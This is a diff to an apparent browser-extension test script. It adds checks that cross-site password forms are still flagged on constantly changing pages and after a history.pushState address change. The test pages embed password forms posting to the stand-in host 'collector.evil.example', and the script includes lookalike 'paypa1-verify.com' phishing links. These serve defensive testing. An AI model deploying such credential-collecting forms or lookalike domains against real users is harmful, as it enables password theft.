@@ -15,6 +15,8 @@ and checks things the unit tests cannot reach:
   5. A download named like a document but really a program is warned about (badge and popup list); an ordinary
      document download is not; trusted sites and the settings switch are respected. The extension never opens
      or reads the downloaded files.
+  6. A page that never stops changing (a clock) and then adds a password form is still checked.
+  7. A page that changes its address without reloading keeps its page warnings in the popup.
 
 Playwright and Chrome must be installed (pip install playwright; Chrome at /usr/bin/google-chrome,
 or pass --chrome). Pages use made-up data only. Exit code 1 if anything fails.
@@ -44,6 +46,21 @@ setTimeout(() => {
   document.body.appendChild(f);
 }, 7500);
 </script>""",
+    # A clock that changes the page all the time, then a password form that posts to another site.
+    "/clock": """<!doctype html><title>Clock</title><p id="t"></p>
+<script>
+setInterval(() => { t.textContent = Date.now(); }, 300);
+setTimeout(() => {
+  const f = document.createElement("form");
+  f.action = "https://collector.evil.example/p";
+  f.innerHTML = '<input type="password" name="p">';
+  document.body.appendChild(f);
+}, 1500);
+</script>""",
+    # The same form from the start; the address changes after the first check.
+    "/push": """<!doctype html><title>Push</title>
+<form action="https://collector.evil.example/p"><input type="password" name="p"></form>
+<script>setTimeout(() => history.pushState({}, "", "/push-moved"), 1500);</script>""",
     "/hover": """<!doctype html><title>Links</title><body style="margin:20px;font:16px sans-serif">
 <p><a id="real" href="http://paypa1-verify.com/login">real hover target</a></p>
 <p><a id="fake" href="http://paypa1-verify.com/signin">synthetic hover target</a></p>
@@ -150,6 +167,25 @@ def main():
         reasons = " | ".join(result["reasons"]) if result else ""
         check("a password form added after several quiet DOM changes is still checked",
               "different website" in reasons, "the cross-site form reason is present" if "different website" in reasons else f"reasons: {reasons[:120]}")
+        page.close()
+
+        # 6. a page that never stops changing
+        url = f"{base}/clock"
+        page = open_page(url)
+        page.wait_for_timeout(5000)
+        _, result = popup_result(url)
+        check("a login form on a page that never stops changing is still checked",
+              any("different website" in r for r in (result or {}).get("reasons", [])))
+        page.close()
+
+        # 7. address changed without a page load
+        url = f"{base}/push"
+        page = open_page(url)
+        page.wait_for_timeout(3000)
+        tab_ids[page.url] = tab_ids[url]
+        _, result = popup_result(page.url)
+        check("page warnings stay after the address changes without a reload",
+              page.url.endswith("/push-moved") and any("different website" in r for r in (result or {}).get("reasons", [])))
         page.close()
 
         # 2. hover badge, real and made-up
